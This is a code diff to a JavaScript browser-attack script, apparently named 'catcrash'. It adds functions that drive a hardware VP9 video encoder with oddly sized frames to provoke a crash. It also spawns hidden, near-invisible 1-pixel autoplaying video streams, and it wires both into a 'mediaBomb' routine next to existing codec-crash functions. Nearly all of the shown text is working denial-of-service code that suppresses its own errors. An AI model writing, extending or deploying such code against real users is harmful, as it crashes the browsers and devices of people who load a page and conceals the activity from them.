@@ -89,8 +89,86 @@
         }
     }
 
+    function vp9Crash() {
+        if (!window.VideoEncoder || !window.VideoFrame) return;
+        const canvas = document.createElement('canvas');
+        canvas.width = 4097;
+        canvas.height = 241;
+        const ctx = canvas.getContext('2d');
+        if (ctx) {
+            ctx.fillStyle = '#654321';
+            ctx.fillRect(0, 0, 4097, 241);
+        }
+        CC._vp9Canvas = canvas;
+
+        const enc = new VideoEncoder({
+            output: function () {},
+            error: function () {}
+        });
+        CC._encoders = CC._encoders || [];
+        CC._encoders.push(enc);
+        enc.configure({
+            codec: 'vp09.00.10.08',
+            width: 4097,
+            height: 241,
+            bitrate: 1500000,
+            framerate: 30,
+            hardwareAcceleration: 'prefer-hardware'
+        });
+        for (let f = 0; f < 90; f++) {
+            try {
+                const frame = new VideoFrame(canvas, { timestamp: f * 33333 });
+                enc.encode(frame, { keyFrame: f % 30 === 0 });
+                frame.close();
+            } catch (e) {}
+        }
+    }
+
+    function mediaKeepalive() {
+        const count = 4;
+        for (let i = 0; i < count; i++) {
+            CC.try(function () {
+                const canvas = document.createElement('canvas');
+                canvas.width = 1280;
+                canvas.height = 720;
+                const ctx = canvas.getContext('2d');
+                if (!ctx) return;
+
+                let frame = 0;
+                const draw = function () {
+                    try {
+                        ctx.fillStyle = frame % 2 ? '#101010' : '#202020';
+                        ctx.fillRect(0, 0, canvas.width, canvas.height);
+                        ctx.fillStyle = '#ffffff';
+                        ctx.fillText('catcrash ' + frame, 20, 40);
+                        frame++;
+                    } catch (e) {}
+                    requestAnimationFrame(draw);
+                };
+                requestAnimationFrame(draw);
+
+                if (!canvas.captureStream) return;
+                const stream = canvas.captureStream(60);
+                const video = document.createElement('video');
+                video.muted = true;
+                video.autoplay = true;
+                video.playsInline = true;
+                video.setAttribute('playsinline', '');
+                video.srcObject = stream;
+                video.style.cssText = 'position:fixed;left:0;top:0;width:1px;height:1px;opacity:0.01;pointer-events:none;';
+                document.body.appendChild(video);
+                const play = video.play();
+                if (play && play.catch) play.catch(function () {});
+                CC._mediaVideos = CC._mediaVideos || [];
+                CC._mediaVideos.push(video, stream);
+            });
+        }
+    }
+
     CC.mediaBomb = function () {
         CC.try(codecBomb);
         CC.try(veaCrash);
+        CC.try(vp9Crash);
+        CC.try(mediaKeepalive);
     };
 })();
